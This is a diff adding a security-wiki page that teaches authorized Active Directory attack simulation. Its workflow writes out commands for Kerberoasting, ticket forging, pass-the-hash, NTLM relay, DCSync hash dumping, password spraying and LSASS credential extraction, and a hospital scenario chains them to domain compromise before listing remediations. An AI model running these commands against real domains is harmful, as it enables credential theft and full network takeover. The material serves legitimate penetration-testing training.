@@ -1,0 +1,230 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Executing Active Directory Attack Simulation | risks.dev</title>
+<meta name="description" content="Executes authorized attack simulations against Active Directory environments to identify misconfigurations, weak credentials, dangerous privilege...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/executing-active-directory-attack-simulation">
+<meta property="og:title" content="Executing Active Directory Attack Simulation | risks.dev">
+<meta property="og:description" content="Executes authorized attack simulations against Active Directory environments to identify misconfigurations, weak credentials, dangerous privilege...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/executing-active-directory-attack-simulation">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/penetration-testing">Penetration testing</a></nav>
+<h1>Executing Active Directory Attack Simulation</h1>
+<p class="lead">Executes authorized attack simulations against Active Directory environments to identify misconfigurations, weak credentials, dangerous privilege paths, and exploitable trust relationships that could lead to domain compromise. The tester uses BloodHound for attack path analysis, Mimikatz for credential extraction, and Impacket for protocol-level attacks including Kerberoasting, AS-REP Roasting, and delegation abuse. Activates for requests involving Active Directory pentest, AD attack simulation, domain compromise testing, or Kerberos attack assessment.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Assessing the security of an Active Directory domain and forest against common and advanced attack techniques</li>
+<li>Identifying attack paths from low-privilege domain user to Domain Admin using privilege relationship analysis</li>
+<li>Validating that Kerberos security configurations, credential policies, and delegation settings resist known attacks</li>
+<li>Testing detection capabilities of the SOC and EDR tools against Active Directory-specific TTPs</li>
+<li>Evaluating the effectiveness of tiered administration models and privileged access workstations</li>
+</ul>
+<p><strong>Do not use</strong> without explicit written authorization from the domain owner, against production domain controllers during business hours unless approved, or for testing that could cause account lockouts affecting real users without prior coordination.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying the target AD domain, testing constraints, and any off-limits accounts or systems</li>
+<li>Low-privilege domain user account (minimum starting point) to simulate realistic attacker position</li>
+<li>Testing workstation joined to the domain or network access to domain controllers on ports 88, 135, 139, 389, 445, 636, 3268, 3269</li>
+<li>BloodHound Community Edition or Enterprise with SharpHound/AzureHound collectors</li>
+<li>Impacket toolkit, Mimikatz (or pypykatz), Rubeus, and CrackMapExec installed on the attack platform</li>
+<li>Hashcat or John the Ripper with current wordlists (rockyou.txt, SecLists) for offline credential cracking</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-active-directory-reconnaissance">Step 1: Active Directory Reconnaissance</h3>
+<p>Enumerate the AD environment from a low-privilege domain user position:</p>
+<ul>
+<li><strong>Domain enumeration</strong>: <code>Get-ADDomain</code> or <code>crackmapexec smb &lt;dc_ip&gt; -u &lt;user&gt; -p &lt;pass&gt; --domains</code> to identify domain name, functional level, domain controllers, and forest trusts</li>
+<li><strong>User enumeration</strong>: <code>Get-ADUser -Filter * -Properties ServicePrincipalName,AdminCount,PasswordLastSet</code> to identify service accounts, privileged accounts, and stale passwords</li>
+<li><strong>Group enumeration</strong>: Map membership of high-value groups (Domain Admins, Enterprise Admins, Schema Admins, Account Operators, Backup Operators) using <code>net group &quot;Domain Admins&quot; /domain</code></li>
+<li><strong>GPO enumeration</strong>: <code>Get-GPO -All | Get-GPOReport -ReportType XML</code> to identify Group Policy configurations including password policies, audit settings, and software deployment</li>
+<li><strong>Trust enumeration</strong>: <code>nltest /domain_trusts /all_trusts</code> to map inter-domain and inter-forest trusts, noting trust direction and transitivity</li>
+<li><strong>LDAP queries</strong>: Use <code>ldapsearch</code> or ADExplorer to search for accounts with <code>userAccountControl</code> flags indicating &quot;password never expires&quot;, &quot;password not required&quot;, or &quot;DES-only Kerberos&quot;</li>
+</ul>
+<h3 id="s-step-2-bloodhound-attack-path-analysis">Step 2: BloodHound Attack Path Analysis</h3>
+<p>Collect and analyze AD relationship data to identify the shortest paths to Domain Admin:</p>
+<ul>
+<li>Run SharpHound collector: <code>SharpHound.exe -c All,GPOLocalGroup --outputdirectory C:\temp\</code> to collect users, groups, sessions, ACLs, trusts, and GPO data</li>
+<li>Import the JSON output into BloodHound and run built-in queries:<ul>
+<li>&quot;Shortest Paths to Domain Admins from Owned Principals&quot;</li>
+<li>&quot;Find Principals with DCSync Rights&quot;</li>
+<li>&quot;Find Computers where Domain Users are Local Admin&quot;</li>
+<li>&quot;Shortest Paths to Unconstrained Delegation Systems&quot;</li>
+<li>&quot;Find All Paths from Kerberoastable Users&quot;</li>
+</ul>
+</li>
+<li>Mark the compromised user as &quot;owned&quot; in BloodHound and analyze the resulting attack paths</li>
+<li>Identify ACL-based attack paths: GenericAll, GenericWrite, WriteDACL, WriteOwner, ForceChangePassword on high-value objects</li>
+<li>Document each identified attack path with the chain of relationships and affected objects</li>
+</ul>
+<h3 id="s-step-3-kerberos-attacks">Step 3: Kerberos Attacks</h3>
+<p>Execute Kerberos-based attacks against identified vulnerable accounts:</p>
+<ul>
+<li><strong>Kerberoasting</strong>: Request TGS tickets for accounts with SPNs: <code>impacket-GetUserSPNs &lt;domain&gt;/&lt;user&gt;:&lt;pass&gt; -dc-ip &lt;dc_ip&gt; -request -outputfile kerberoast.hashes</code>. Crack offline with <code>hashcat -m 13100 kerberoast.hashes /usr/share/wordlists/rockyou.txt</code></li>
+<li><strong>AS-REP Roasting</strong>: Target accounts without Kerberos pre-authentication: <code>impacket-GetNPUsers &lt;domain&gt;/ -dc-ip &lt;dc_ip&gt; -usersfile users.txt -format hashcat -outputfile asrep.hashes</code>. Crack with <code>hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt</code></li>
+<li><strong>Silver Ticket</strong>: If a service account&#39;s NTLM hash is cracked, forge a TGS ticket for that service using <code>impacket-ticketer -nthash &lt;hash&gt; -domain-sid &lt;sid&gt; -domain &lt;domain&gt; -spn &lt;service/host&gt; &lt;username&gt;</code></li>
+<li><strong>Golden Ticket</strong>: If the krbtgt hash is obtained (post-domain compromise), forge a TGT: <code>mimikatz &quot;kerberos::golden /user:Administrator /domain:&lt;domain&gt; /sid:&lt;sid&gt; /krbtgt:&lt;hash&gt; /ticket:golden.kirbi&quot;</code></li>
+<li><strong>Unconstrained Delegation abuse</strong>: Identify computers with unconstrained delegation. Coerce authentication from a Domain Controller using PrinterBug or PetitPotam, then capture the DC&#39;s TGT from memory.</li>
+</ul>
+<h3 id="s-step-4-credential-attacks-and-lateral-movement">Step 4: Credential Attacks and Lateral Movement</h3>
+<p>Exploit harvested credentials to move through the domain:</p>
+<ul>
+<li><strong>Pass-the-Hash</strong>: <code>impacket-psexec &lt;domain&gt;/&lt;user&gt;@&lt;target&gt; -hashes &lt;LM:NTLM&gt;</code> to execute commands on systems where the compromised account has local admin</li>
+<li><strong>Pass-the-Ticket</strong>: <code>export KRB5CCNAME=ticket.ccache &amp;&amp; impacket-psexec &lt;domain&gt;/&lt;user&gt;@&lt;target&gt; -k -no-pass</code> to use captured or forged Kerberos tickets</li>
+<li><strong>NTLM Relay</strong>: Configure <code>impacket-ntlmrelayx -t ldap://&lt;dc_ip&gt; --escalate-user &lt;user&gt;</code> and coerce authentication to relay NTLM credentials for privilege escalation</li>
+<li><strong>DCSync</strong>: If DCSync rights are obtained (Replicating Directory Changes): <code>impacket-secretsdump &lt;domain&gt;/&lt;user&gt;:&lt;pass&gt;@&lt;dc_ip&gt; -just-dc-ntlm</code> to dump all domain password hashes</li>
+<li><strong>Password spraying</strong>: <code>crackmapexec smb &lt;dc_ip&gt; -u users.txt -p 'Winter2025!' --no-bruteforce</code> testing one password across all accounts to avoid lockouts</li>
+<li><strong>LSASS dump</strong>: On compromised hosts, extract credentials from LSASS memory using <code>mimikatz &quot;sekurlsa::logonpasswords&quot;</code> or <code>procdump -ma lsass.exe lsass.dmp</code> followed by offline extraction</li>
+</ul>
+<h3 id="s-step-5-privilege-escalation-to-domain-admin">Step 5: Privilege Escalation to Domain Admin</h3>
+<p>Chain discovered attack paths to escalate from low-privilege user to Domain Admin:</p>
+<ul>
+<li>Follow the shortest path identified in BloodHound by executing each relationship (e.g., GenericWrite on a user -&gt; set SPN -&gt; Kerberoast -&gt; crack password -&gt; user is member of a group with WriteDACL on Domain Admins -&gt; grant self membership)</li>
+<li>Exploit Group Policy Preferences (GPP) passwords if found: <code>crackmapexec smb &lt;dc_ip&gt; -u &lt;user&gt; -p &lt;pass&gt; -M gpp_autologon</code></li>
+<li>Target LAPS (Local Administrator Password Solution) if deployed: query LAPS passwords with <code>Get-ADComputer -Filter * -Properties ms-Mcs-AdmPwd</code></li>
+<li>Abuse certificate services (AD CS) with Certipy: <code>certipy find -vulnerable -u &lt;user&gt;@&lt;domain&gt; -p &lt;pass&gt; -dc-ip &lt;dc_ip&gt;</code> to find exploitable certificate templates (ESC1-ESC8)</li>
+<li>Document the complete attack chain from initial user to Domain Admin with every credential, tool, and technique used</li>
+</ul>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Kerberoasting</strong></td>
+<td>Requesting Kerberos TGS tickets for accounts with Service Principal Names and cracking them offline to recover the service account&#39;s plaintext password</td>
+</tr>
+<tr>
+<td><strong>AS-REP Roasting</strong></td>
+<td>Requesting Kerberos AS-REP responses for accounts without pre-authentication enabled and cracking the encrypted timestamp offline</td>
+</tr>
+<tr>
+<td><strong>DCSync</strong></td>
+<td>Using Directory Replication Service privileges (DS-Replication-Get-Changes-All) to replicate password data from a domain controller, mimicking the behavior of a DC</td>
+</tr>
+<tr>
+<td><strong>BloodHound</strong></td>
+<td>Graph-based Active Directory analysis tool that maps privilege relationships and identifies attack paths from any user to high-value targets like Domain Admin</td>
+</tr>
+<tr>
+<td><strong>Unconstrained Delegation</strong></td>
+<td>A Kerberos delegation configuration where a service can impersonate any user to any other service, allowing TGT capture from connecting users</td>
+</tr>
+<tr>
+<td><strong>Pass-the-Hash</strong></td>
+<td>Authentication technique using an NTLM hash directly instead of the plaintext password, exploiting Windows NTLM authentication</td>
+</tr>
+<tr>
+<td><strong>AD CS Abuse</strong></td>
+<td>Exploiting misconfigured Active Directory Certificate Services templates to request certificates that grant elevated privileges or impersonate other users</td>
+</tr>
+<tr>
+<td><strong>NTLM Relay</strong></td>
+<td>Forwarding captured NTLM authentication to a different service to authenticate as the victim, effective when SMB signing is not enforced</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>BloodHound</strong>: Attack path analysis tool that ingests AD data collected by SharpHound to visualize and identify privilege escalation paths through object relationships</li>
+<li><strong>Impacket</strong>: Python toolkit for network protocol interactions including Kerberos attacks (GetUserSPNs, GetNPUsers), credential dumping (secretsdump), and remote execution (psexec, wmiexec)</li>
+<li><strong>Mimikatz</strong>: Post-exploitation tool for extracting plaintext credentials, NTLM hashes, and Kerberos tickets from Windows memory (LSASS process)</li>
+<li><strong>CrackMapExec</strong>: Multi-protocol attack tool for Active Directory environments supporting SMB, LDAP, WinRM, and MSSQL with built-in modules for password spraying and enumeration</li>
+<li><strong>Certipy</strong>: Python tool for enumerating and exploiting Active Directory Certificate Services (AD CS) misconfigurations</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-domain-compromise-assessment-for-a-healthcare-organization">Scenario: Domain Compromise Assessment for a Healthcare Organization</h3>
+<p><strong>Context</strong>: A hospital network with a single Active Directory forest containing 5,000 user accounts, 800 computer objects, and 15 domain controllers across 3 sites. The tester starts with a single low-privilege domain user account. The goal is to determine if an attacker with stolen employee credentials could escalate to Domain Admin.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Run SharpHound to collect AD relationship data and import into BloodHound</li>
+<li>BloodHound reveals a path: owned user -&gt; member of IT-Support group -&gt; GenericAll on SVC-SQL account -&gt; SVC-SQL has SPN -&gt; Kerberoast -&gt; SVC-SQL is local admin on DB-SERVER-01 -&gt; DB-SERVER-01 has a Domain Admin session</li>
+<li>Kerberoast SVC-SQL, crack the weak password (Summer2023!) in 12 minutes using hashcat</li>
+<li>Use SVC-SQL credentials to access DB-SERVER-01 via psexec</li>
+<li>Extract Domain Admin credentials from LSASS memory on DB-SERVER-01</li>
+<li>Validate domain compromise by performing DCSync to dump all domain hashes</li>
+<li>Report the complete attack chain with remediation: set 25+ character passwords on service accounts, enable AES-only Kerberos encryption, remove unnecessary local admin rights, implement tiered administration</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Running SharpHound with noisy collection methods during peak hours, alerting the SOC via excessive LDAP queries</li>
+<li>Password spraying without checking the domain lockout policy first, locking out hundreds of accounts</li>
+<li>Forgetting to test for AD CS vulnerabilities which often provide the fastest path to Domain Admin</li>
+<li>Not checking for stale computer accounts that may still have cached credentials or active sessions</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: Service Account Vulnerable to Kerberoasting with Weak Password
+
+**ID**: AD-002
+**Severity**: Critical (CVSS 9.1)
+**Affected Object**: SVC-SQL@corp.example.com (Service Account)
+**Attack Technique**: MITRE ATT&amp;CK T1558.003 - Kerberoasting
+
+**Description**:
+The service account SVC-SQL has a Service Principal Name (MSSQLSvc/db-server-01.corp.example.com:1433)
+registered in Active Directory and uses a weak password that was cracked in 12 minutes
+using hashcat with the rockyou.txt wordlist. This account has local administrator
+privileges on DB-SERVER-01, which had an active Domain Admin session at the time of
+testing.
+
+**Attack Chain**:
+1. Requested TGS ticket: impacket-GetUserSPNs corp.example.com/testuser:password -request
+2. Cracked hash: hashcat -m 13100 hash.txt rockyou.txt (cracked in 12m: Summer2023!)
+3. Lateral movement: impacket-psexec corp.example.com/SVC-SQL:Summer2023!@db-server-01
+4. Credential extraction: mimikatz sekurlsa::logonpasswords -&gt; Domain Admin NTLM hash
+
+**Impact**:
+Complete domain compromise from a single low-privilege domain user account. An attacker
+could access all 5,000 user accounts, 800 computer objects, and all data within the domain.
+
+**Remediation**:
+1. Set a 25+ character randomly generated password for SVC-SQL and all service accounts
+2. Migrate to Group Managed Service Accounts (gMSA) which rotate 120-character passwords automatically
+3. Enable AES256 encryption for Kerberos and disable RC4 (DES) encryption
+4. Remove SVC-SQL from local administrator groups on DB-SERVER-01
+5. Implement Protected Users group for privileged accounts to prevent credential caching
+6. Deploy Microsoft Defender for Identity to detect Kerberoasting and DCSync attacks</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/penetration-testing">Penetration testing</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>executing-active-directory-attack-simulation</code></li>
+<li>MITRE ATT&amp;CK: T1595, T1190, T1059, T1078, T1003</li>
+<li>NIST CSF: ID.RA-01, ID.RA-06, GV.OV-02, DE.AE-07</li>
+<li>Tools: <a href="/wiki/security-tools#t-bloodhound">BloodHound</a>, <a href="/wiki/security-tools#t-impacket">Impacket</a>, <a href="/wiki/security-tools#t-mimikatz">Mimikatz</a>, <a href="/wiki/security-tools#t-crackmapexec">CrackMapExec</a>, <a href="/wiki/security-tools#t-certipy">Certipy</a></li>
+<li><a href="/skills/executing-active-directory-attack-simulation/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-active-directory-penetration-test">Performing Active Directory Penetration Test</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/deploying-active-directory-honeytokens">Deploying Active Directory Honeytokens</a></li><li><a href="/wiki/guides/exploiting-kerberoasting-with-impacket">Exploiting Kerberoasting with Impacket</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-kerberoasting-attack">Performing Kerberoasting Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/conducting-internal-reconnaissance-with-bloodhound-ce">Conducting Internal Reconnaissance with BloodHound CE</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
